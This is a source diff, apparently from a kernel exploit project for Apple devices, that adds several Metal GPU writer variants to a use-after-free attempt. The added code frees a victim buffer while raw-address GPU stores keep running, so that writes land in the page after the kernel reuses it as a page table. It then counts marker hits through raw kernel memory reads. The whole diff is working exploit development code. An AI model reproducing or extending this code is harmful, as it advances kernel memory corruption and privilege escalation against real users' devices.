@@ -7425,6 +7425,42 @@ static void *F15FaultThread(void *arg)
     return NULL;
 }
 
+
+// ---- v110: continuous MTL4 raw-address GPU writer thread -------------------
+static volatile int g_v110run = 0;
+static uint64_t g_v111gva = 0;
+static void *g_v111cpu = NULL;
+static NSUInteger g_victim_sz = 16384;
+static volatile long g_v110cnt = 0;
+static id<MTLDevice> g_v110dev;
+static id<MTL4CommandQueue> g_v110q;
+static id<MTL4CommandAllocator> g_v110alloc;
+static id<MTL4ArgumentTable> g_v110at;
+static id<MTLComputePipelineState> g_v110pso;
+static void *V110WriterThread(void *arg)
+{
+    (void)arg;
+    @autoreleasepool {
+        while (g_v110run) {
+            @autoreleasepool {
+                id<MTL4CommandBuffer> cb4 = [g_v110dev newCommandBuffer];
+                if (!cb4) break;
+                [cb4 beginCommandBufferWithAllocator:g_v110alloc];
+                id<MTL4ComputeCommandEncoder> en4 = [cb4 computeCommandEncoder];
+                [en4 setComputePipelineState:g_v110pso];
+                [en4 setArgumentTable:g_v110at];
+                [en4 dispatchThreads:MTLSizeMake(4096,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                [en4 endEncoding];
+                [cb4 endCommandBuffer];
+                [g_v110q commit:&cb4 count:1 options:nil];
+                g_v110cnt++;
+                usleep(200);
+            }
+        }
+    }
+    return NULL;
+}
+
 static void Stage3Unpin32Entry(void)
 {
     int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
@@ -7570,11 +7606,15 @@ static void Stage3Unpin32Entry(void)
                 id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
                 id<MTLComputePipelineState> pso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"k"] error:&err] : nil;
                 for (int i = 0; i < 4; ++i) vics[i] = nil;
+                NSUInteger vsz = 16384;
+                { const char *senv = getenv("F86VICTIM_SZ"); if (senv) { int sv = atoi(senv); if (sv >= 4096 && sv <= 16384) vsz = (NSUInteger)sv; } }
+                g_victim_sz = vsz;
                 for (int i = 0; i < 4; ++i) {
-                    vics[i] = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+                    vics[i] = [dev newBufferWithLength:vsz options:MTLResourceStorageModeShared];
                     if (!vics[i]) break;
-                    for (int j = 0; j < 2048; ++j) ((uint64_t *)vics[i].contents)[j] = vcan + (uint64_t)i;
+                    for (NSUInteger j = 0; j < vsz/8; ++j) ((uint64_t *)vics[i].contents)[j] = vcan + (uint64_t)i;
                 }
+                PLog(@"ATT%d victim size=%lu", attempt, (unsigned long)vsz);
                 if (!dev) { PLog(@"ATT%d MTLCreateSystemDefaultDevice returned nil", attempt); continue; }
                 if (!vics[3]) { PLog(@"ATT%d vics alloc fail (dev=%p q=%p)", attempt, dev, q); dev=nil; q=nil; continue; }
                 if (pso) {
@@ -7780,13 +7820,251 @@ static void Stage3Unpin32Entry(void)
             for (int t = 0; t < 6; ++t)
                 pthread_create(&fth[t], NULL, F15FaultThread, (void *)(intptr_t)t);
             usleep(1000);
-            if (vics[0] && vics[0].contents) memset(vics[0].contents, 0, 16384);
+            if (vics[0] && vics[0].contents) memset(vics[0].contents, 0, g_victim_sz);
+            // ---- v108 (GPU writer): queue many compute writes to the victim
+            // GPU VA BEFORE release so some GPU stores are still in flight when
+            // the backing page is freed and retyped to type=20 (L3 table).
+            // If a stale GMMU translation survives the retype TLBI (trust-based
+            // on 24A437), a GPU store can land in the page-table page.
+            if (getenv("F86V108") != NULL) {
+                NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                  "kernel void gw(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g & 2047] = 0xDEADBEEFCAFEBABEULL; }\n";
+                NSError *errW = nil;
+                id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&errW];
+                id<MTLComputePipelineState> psoW = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"gw"] error:&errW] : nil;
+                PLog(@"F86 v108 psoW=%p err=%s", psoW, errW ? errW.localizedDescription.UTF8String : "-");
+                if (psoW && vics[0]) {
+                    int nq = 32;
+                    const char *qenv = getenv("F86V108Q"); if (qenv) nq = atoi(qenv);
+                    for (int k = 0; k < nq; ++k) {
+                        id<MTLCommandBuffer> cbw = [q commandBuffer];
+                        id<MTLComputeCommandEncoder> enw = [cbw computeCommandEncoder];
+                        [enw setComputePipelineState:psoW];
+                        [enw setBuffer:vics[0] offset:0 atIndex:0];
+                        [enw dispatchThreads:MTLSizeMake(4096,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                        [enw endEncoding];
+                        [cbw commit];
+                    }
+                    PLog(@"F86 v108 queued=%d gpu writes (no wait)", nq);
+                }
+            }
+            // ---- v109 (GPU writer via MTL4 raw setAddress): like v108 but the
+            // GPU stores come from a MTL4 compute stream that addresses the
+            // victim's GPU VA as a RAW address (no MTLBuffer reference kept),
+            // so the victim buffer can actually be released/retyped while the
+            // GPU stores are in flight.  Marker value 0xDEADBEEFCAFEBABE.
+            if (getenv("F86V109") != NULL && vics[0]) {
+                uint64_t gv = (uint64_t)vics[0].gpuAddress;
+                NSError *e4 = nil;
+                MTL4CommandQueueDescriptor *qd = [[MTL4CommandQueueDescriptor alloc] init];
+                id<MTL4CommandQueue> m4q = [dev newMTL4CommandQueueWithDescriptor:qd error:&e4];
+                MTL4CommandAllocatorDescriptor *ald = [[MTL4CommandAllocatorDescriptor alloc] init];
+                id<MTL4CommandAllocator> alloc = [dev newCommandAllocatorWithDescriptor:ald error:&e4];
+                MTL4ArgumentTableDescriptor *ad = [[MTL4ArgumentTableDescriptor alloc] init];
+                ad.maxBufferBindCount = 4;
+                id<MTL4ArgumentTable> at = [dev newArgumentTableWithDescriptor:ad error:&e4];
+                NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                  "kernel void gw(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g & 2047] = 0xDEADBEEFCAFEBABEULL; }\n";
+                id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&e4];
+                id<MTLComputePipelineState> psoW = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"gw"] error:&e4] : nil;
+                PLog(@"F86 v109 m4q=%p alloc=%p at=%p psoW=%p gva=%#llx err=%s", m4q, alloc, at, psoW, gv, e4 ? e4.localizedDescription.UTF8String : "-");
+                if (m4q && alloc && at && psoW) {
+                    [at setAddress:(MTLGPUAddress)gv atIndex:0];
+                    int nq = 32;
+                    const char *qenv = getenv("F86V109Q"); if (qenv) nq = atoi(qenv);
+                    for (int k = 0; k < nq; ++k) {
+                        id<MTL4CommandBuffer> cb4 = [dev newCommandBuffer];
+                        [cb4 beginCommandBufferWithAllocator:alloc];
+                        {
+                            id<MTL4ComputeCommandEncoder> en4 = [cb4 computeCommandEncoder];
+                            [en4 setComputePipelineState:psoW];
+                            [en4 setArgumentTable:at];
+                            [en4 dispatchThreads:MTLSizeMake(4096,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                            [en4 endEncoding];
+                        }
+                        [cb4 endCommandBuffer];
+                        [m4q commit:&cb4 count:1 options:nil];
+                    }
+                    PLog(@"F86 v109 queued=%d MTL4 raw-addr GPU writes (no wait)", nq);
+                }
+            }
+            // ---- v110: continuous MTL4 raw-addr GPU writer thread (runs across
+            // purge/release/retype) so some GPU store may land AFTER the kernel
+            // has zeroed/reused the page as an L3 table (type=20).
+            static pthread_t v110th;
+            if (getenv("F86V110") != NULL && vics[0]) {
+                uint64_t gv = (uint64_t)vics[0].gpuAddress;
+                NSError *e4 = nil;
+                MTL4CommandQueueDescriptor *qd = [[MTL4CommandQueueDescriptor alloc] init];
+                g_v110q = [dev newMTL4CommandQueueWithDescriptor:qd error:&e4];
+                MTL4CommandAllocatorDescriptor *ald = [[MTL4CommandAllocatorDescriptor alloc] init];
+                g_v110alloc = [dev newCommandAllocatorWithDescriptor:ald error:&e4];
+                MTL4ArgumentTableDescriptor *ad = [[MTL4ArgumentTableDescriptor alloc] init];
+                ad.maxBufferBindCount = 4;
+                g_v110at = [dev newArgumentTableWithDescriptor:ad error:&e4];
+                NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                  "kernel void gw(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g & 2047] = 0xDEADBEEFCAFEBABEULL; }\n";
+                id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&e4];
+                g_v110pso = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"gw"] error:&e4] : nil;
+                g_v110dev = dev;
+                PLog(@"F86 v110 q=%p alloc=%p at=%p pso=%p gva=%#llx err=%s", g_v110q, g_v110alloc, g_v110at, g_v110pso, gv, e4 ? e4.localizedDescription.UTF8String : "-");
+                if (g_v110q && g_v110alloc && g_v110at && g_v110pso) {
+                    [g_v110at setAddress:(MTLGPUAddress)gv atIndex:0];
+                    if (getenv("F86V112") != NULL && vics[0]) {
+                        // controlE: wr kernel (o[g], 2048 threads) to victim BEFORE release
+                        NSString *srcE = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                          "kernel void wr(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g]=0xDEADBEEFCAFEBABEULL; }\n";
+                        NSError *eE = nil;
+                        id<MTLLibrary> lE = [dev newLibraryWithSource:srcE options:nil error:&eE];
+                        id<MTLComputePipelineState> pE = lE ? [dev newComputePipelineStateWithFunction:[lE newFunctionWithName:@"wr"] error:&eE] : nil;
+                        PLog(@"F86 v112 controlE pE=%p err=%s", pE, eE ? eE.localizedDescription.UTF8String : "-");
+                        if (pE) {
+                            memset((void *)vics[0].contents, 0, g_victim_sz);
+                            id<MTL4CommandBuffer> cbd = [dev newCommandBuffer];
+                            [cbd beginCommandBufferWithAllocator:g_v110alloc];
+                            id<MTL4ComputeCommandEncoder> end = [cbd computeCommandEncoder];
+                            [end setComputePipelineState:pE];
+                            [end setArgumentTable:g_v110at];
+                            [end dispatchThreads:MTLSizeMake(g_victim_sz/8,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                            [end endEncoding];
+                            [cbd endCommandBuffer];
+                            [g_v110q commit:&cbd count:1 options:nil];
+                            usleep(50000);
+                            int dch = 0;
+                            for (NSUInteger i = 0; i < g_victim_sz/8; ++i) if (((uint64_t *)vics[0].contents)[i] == 0xDEADBEEFCAFEBABEULL) dch++;
+                            PLog(@"F86 v112 controlE wr-victim before release marker=%d/2048", dch);
+                            // controlF: fresh 16KB buffer via MTL4 raw write (size test)
+                            for (int szk = 1; szk <= 4; ++szk) {
+                                NSUInteger bsz = (NSUInteger)szk * 4096;
+                                id<MTLBuffer> b16 = [dev newBufferWithLength:bsz options:MTLResourceStorageModeShared];
+                                if (!b16) continue;
+                                memset(b16.contents, 0, bsz);
+                                [g_v110at setAddress:(MTLGPUAddress)(uint64_t)b16.gpuAddress atIndex:0];
+                                id<MTL4CommandBuffer> cbf = [dev newCommandBuffer];
+                                [cbf beginCommandBufferWithAllocator:g_v110alloc];
+                                id<MTL4ComputeCommandEncoder> enf = [cbf computeCommandEncoder];
+                                [enf setComputePipelineState:pE];
+                                [enf setArgumentTable:g_v110at];
+                                [enf dispatchThreads:MTLSizeMake((NSUInteger)(bsz/8),1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                [enf endEncoding];
+                                [cbf endCommandBuffer];
+                                [g_v110q commit:&cbf count:1 options:nil];
+                                usleep(50000);
+                                int fch = 0;
+                                for (NSUInteger i = 0; i < bsz/8; ++i) if (((uint64_t *)b16.contents)[i] == 0xDEADBEEFCAFEBABEULL) fch++;
+                                PLog(@"F86 v112 controlF size=%lu gva=%#llx marker=%d/%lu", (unsigned long)bsz, (uint64_t)b16.gpuAddress, fch, (unsigned long)(bsz/8));
+                                [g_v110at setAddress:(MTLGPUAddress)gv atIndex:0];
+                            }
+                        }
+                    }
+                    g_v110run = 1; g_v110cnt = 0;
+                    pthread_create(&v110th, NULL, V110WriterThread, NULL);
+                    PLog(@"F86 v110 writer thread started");
+                }
+            }
+            if (vics[0]) { g_v111gva = (uint64_t)vics[0].gpuAddress; g_v111cpu = vics[0].contents; }
             NSUInteger ps = 0;
             if ([vics[0] respondsToSelector:@selector(setPurgeableState:)])
                 ps = [vics[0] setPurgeableState:MTLPurgeableStateEmpty];
             PLog(@"F29 purge=%lu t=%llu", (unsigned long)ps,
                  (unsigned long long)(mach_absolute_time()/1000000ULL));
             vics[0] = nil;
+            // ---- v111: start the MTL4 raw-addr GPU writer AFTER release, so
+            // writes ride the async teardown window (stale GMMU translation)
+            // while the kernel reallocates/retypes the page.
+            if (getenv("F86V111") != NULL) {
+                static pthread_t v111th;
+                uint64_t gv111 = g_v111gva;
+                NSError *e4 = nil;
+                MTL4CommandQueueDescriptor *qd = [[MTL4CommandQueueDescriptor alloc] init];
+                g_v110q = [dev newMTL4CommandQueueWithDescriptor:qd error:&e4];
+                MTL4CommandAllocatorDescriptor *ald = [[MTL4CommandAllocatorDescriptor alloc] init];
+                g_v110alloc = [dev newCommandAllocatorWithDescriptor:ald error:&e4];
+                MTL4ArgumentTableDescriptor *ad = [[MTL4ArgumentTableDescriptor alloc] init];
+                ad.maxBufferBindCount = 4;
+                g_v110at = [dev newArgumentTableWithDescriptor:ad error:&e4];
+                NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                  "kernel void gw(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g & 2047] = 0xDEADBEEFCAFEBABEULL; }\n";
+                id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&e4];
+                g_v110pso = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"gw"] error:&e4] : nil;
+                g_v110dev = dev;
+                PLog(@"F86 v111 q=%p at=%p pso=%p gva=%#llx err=%s", g_v110q, g_v110at, g_v110pso, gv111, e4 ? e4.localizedDescription.UTF8String : "-");
+                if (g_v110q && g_v110alloc && g_v110at && g_v110pso) {
+                    [g_v110at setAddress:(MTLGPUAddress)gv111 atIndex:0];
+                    if (getenv("F86V112") != NULL) {
+                        // exact replication of mtl4_detach FIRE2 (proven working
+                        // on T8150): kernel rd copies p[g] -> o[g] via raw setAddress
+                        static id<MTLBuffer> v112in = nil, v112out = nil;
+                        if (!v112in) {
+                            v112in = [dev newBufferWithLength:256 options:MTLResourceStorageModeShared];
+                            v112out = [dev newBufferWithLength:256 options:MTLResourceStorageModeShared];
+                            for (int i = 0; i < 64; ++i) ((uint32_t *)v112in.contents)[i] = 0xAAAA0000u | (uint32_t)i;
+                            memset(v112out.contents, 0, 256);
+                        }
+                        PLog(@"F86 v112 in=%p gva=%#llx out=%p gva=%#llx",
+                             v112in, v112in ? (uint64_t)v112in.gpuAddress : 0, v112out, v112out ? (uint64_t)v112out.gpuAddress : 0);
+                        if (v112in && v112out) {
+                            NSString *src2 = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                              "kernel void rd(device const uint* p[[buffer(0)]],device uint* o[[buffer(1)]],uint g[[thread_position_in_grid]]){o[g]=p[g];}\n";
+                            NSError *e5 = nil;
+                            id<MTLLibrary> l2 = [dev newLibraryWithSource:src2 options:nil error:&e5];
+                            id<MTLComputePipelineState> p2 = l2 ? [dev newComputePipelineStateWithFunction:[l2 newFunctionWithName:@"rd"] error:&e5] : nil;
+                            PLog(@"F86 v112 p2=%p err=%s", p2, e5 ? e5.localizedDescription.UTF8String : "-");
+                            if (p2) {
+                                [g_v110at setAddress:(MTLGPUAddress)(uint64_t)v112in.gpuAddress atIndex:0];
+                                [g_v110at setAddress:(MTLGPUAddress)(uint64_t)v112out.gpuAddress atIndex:1];
+                                memset(v112out.contents, 0, 256);
+                                id<MTL4CommandBuffer> cb4 = [dev newCommandBuffer];
+                                [cb4 beginCommandBufferWithAllocator:g_v110alloc];
+                                {
+                                    id<MTL4ComputeCommandEncoder> en4 = [cb4 computeCommandEncoder];
+                                    [en4 setComputePipelineState:p2];
+                                    [en4 setArgumentTable:g_v110at];
+                                    [en4 dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                    [en4 endEncoding];
+                                }
+                                [cb4 endCommandBuffer];
+                                [g_v110q commit:&cb4 count:1 options:nil];
+                                for (int w = 0; w < 5000; ++w) { if (((volatile uint32_t *)v112out.contents)[0] != 0) break; usleep(10); }
+                                PLog(@"F86 v112 controlB out0=%08x out1=%08x (want aaaa0000 aaaa0001)",
+                                     ((uint32_t *)v112out.contents)[0], ((uint32_t *)v112out.contents)[1]);
+                                // controlC: write kernel (rd-style pipeline) writing marker
+                                // into the victim buffer's GPU VA via raw setAddress
+                                if (g_v111cpu) {
+                                    NSString *src3 = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                                      "kernel void wr(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ o[g]=0xDEADBEEFCAFEBABEULL; }\n";
+                                    NSError *e6 = nil;
+                                    id<MTLLibrary> l3 = [dev newLibraryWithSource:src3 options:nil error:&e6];
+                                    id<MTLComputePipelineState> p3 = l3 ? [dev newComputePipelineStateWithFunction:[l3 newFunctionWithName:@"wr"] error:&e6] : nil;
+                                    PLog(@"F86 v112 p3=%p err=%s", p3, e6 ? e6.localizedDescription.UTF8String : "-");
+                                    if (p3) {
+                                        memset(g_v111cpu, 0, 16384);
+                                        memset(v112out.contents, 0, 256);
+                                        // isolate: write to v112out (known-good buffer) at index 1 via rd-style two-buffer kernel
+                                        [g_v110at setAddress:(MTLGPUAddress)(uint64_t)v112out.gpuAddress atIndex:0];
+                                        id<MTL4CommandBuffer> cb5 = [dev newCommandBuffer];
+                                        [cb5 beginCommandBufferWithAllocator:g_v110alloc];
+                                        {
+                                            id<MTL4ComputeCommandEncoder> en5 = [cb5 computeCommandEncoder];
+                                            [en5 setComputePipelineState:p3];
+                                            [en5 setArgumentTable:g_v110at];
+                                            [en5 dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                            [en5 endEncoding];
+                                        }
+                                        [cb5 endCommandBuffer];
+                                        [g_v110q commit:&cb5 count:1 options:nil];
+                                        for (int w = 0; w < 2000; ++w) { if (((volatile uint64_t *)v112out.contents)[0] != 0) break; usleep(10); }
+                                        PLog(@"F86 v112 controlC out0=%016llx (want deadbeefcafebabe)", ((uint64_t *)v112out.contents)[0]);
+                                    }
+                                }
+                            }
+                        }
+                    }
+                    g_v110run = 1; g_v110cnt = 0;
+                    pthread_create(&v111th, NULL, V110WriterThread, NULL);
+                    PLog(@"F86 v111 writer thread started post-release");
+                }
+            }
             for (int k = 0; k < 80; ++k) {
                 META32("f29", vpa[0]);
                 if (g_lastQ == 1 && g_lastW >= 1) {
@@ -7796,6 +8074,14 @@ static void Stage3Unpin32Entry(void)
                     RawRead(vpa[0] + delta, hc, 64);
                     PLog(@"F29 CONTENT %016llx %016llx %016llx %016llx %016llx %016llx %016llx %016llx",
                          hc[0], hc[1], hc[2], hc[3], hc[4], hc[5], hc[6], hc[7]);
+                    if (getenv("F86V108") != NULL || getenv("F86V109") != NULL || getenv("F86V110") != NULL || getenv("F86V111") != NULL) {
+                        int mh = 0;
+                        for (int i = 0; i < 2048; ++i) {
+                            uint64_t v = 0; RawRead(vpa[0] + delta + (uint64_t)i * 8ULL, &v, 8);
+                            if (v == 0xDEADBEEFCAFEBABEULL) mh++;
+                        }
+                        PLog(@"F86 v108 marker hits in victim page=%d", mh);
+                    }
                     usleep(20000);
                     FTE29("hit1");
                     break;
@@ -7805,6 +8091,11 @@ static void Stage3Unpin32Entry(void)
             }
             g_f15run = 0;
             for (int t = 0; t < 6; ++t) pthread_join(fth[t], NULL);
+            if (getenv("F86V110") != NULL || getenv("F86V111") != NULL) {
+                g_v110run = 0;
+                if (getenv("F86V110") != NULL) pthread_join(v110th, NULL);
+                PLog(@"F86 v110/v111 writer stopped cnt=%ld", g_v110cnt);
+            }
             FTE29("keep");
             uint64_t kc[8]; memset(kc, 0, sizeof kc);
             RawRead(vpa[0] + delta, kc, 64);
